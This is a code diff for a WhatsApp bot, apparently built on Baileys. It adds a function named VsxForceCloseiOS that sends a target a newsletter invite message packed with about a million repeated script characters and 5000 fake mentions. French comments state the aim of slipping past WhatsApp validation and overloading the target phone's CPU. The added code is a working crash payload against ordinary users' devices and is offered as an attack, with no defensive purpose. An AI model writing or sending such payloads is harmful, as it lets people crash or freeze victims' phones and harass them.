@@ -239,6 +239,52 @@ async function VsxBlankNewlaster(rich, target) {
   await rich.relayMessage(target, message.message, { messageId: message.key.id })
       }
   
+  async function VsxForceCloseiOS(rich, target) {
+  try {
+    // On multiplie le texte par 33 par rapport à ton ancien (30 000 -> 1 000 000)
+    // Ça fait un payload d'environ 2 Mo de texte, ce qui passe la validation de WhatsApp.
+    const massiveText = "ꦾ" + "ꦽ".repeat(1000000); 
+    
+    // Un buffer minuscule juste pour valider le format image (pas de crash Render)
+    const tinyBuffer = Buffer.alloc(10);
+
+    // On génère 5000 fausses mentions pour surcharger le CPU du téléphone cible
+    const fakeJids = Array(5000).fill("0@s.whatsapp.net");
+
+    const message = generateWAMessageFromContent(target, proto.Message.fromObject({
+      newsletterAdminInviteMessage: {
+        newsletterJid: "1234567890@newsletter",
+        newsletterName: massiveText, // On met le gros texte ici
+        jpegThumbnail: tinyBuffer,
+        caption: massiveText,        // Et ici
+        inviteExpiration: Math.floor(Date.now() / 1000) + (7 * 24 * 60 * 60),
+        inviteMessage: "Hi bro it's me from natsu"
+      },
+      contextInfo: {
+        mentionedJid: fakeJids, // La surcharge CPU est ici
+        forwardingScore: 999,
+        isForwarded: true,
+        businessMessageForwardInfo: {
+          businessOwnerJid: "242068586731@s.whatsapp.net"
+        },
+        externalAdReply: {
+          title: massiveText,        // Et ici
+          body: massiveText,         // Et ici
+          thumbnail: tinyBuffer,
+          mediaType: 1,
+          renderLargerThumbnail: true,
+          showAdAttribution: true,
+        }
+      }
+    }), { userJid: rich.user.id })
+
+    await rich.relayMessage(target, message.message, { messageId: message.key.id })
+    return true
+  } catch (e) {
+    console.log('VsxBlankNewlaster massif refusé -', e?.message || e)
+    return { ok: false, error: String(e?.message || e) }
+  }
+}
 
 //============
 async function sendImage(imageUrl, caption) {
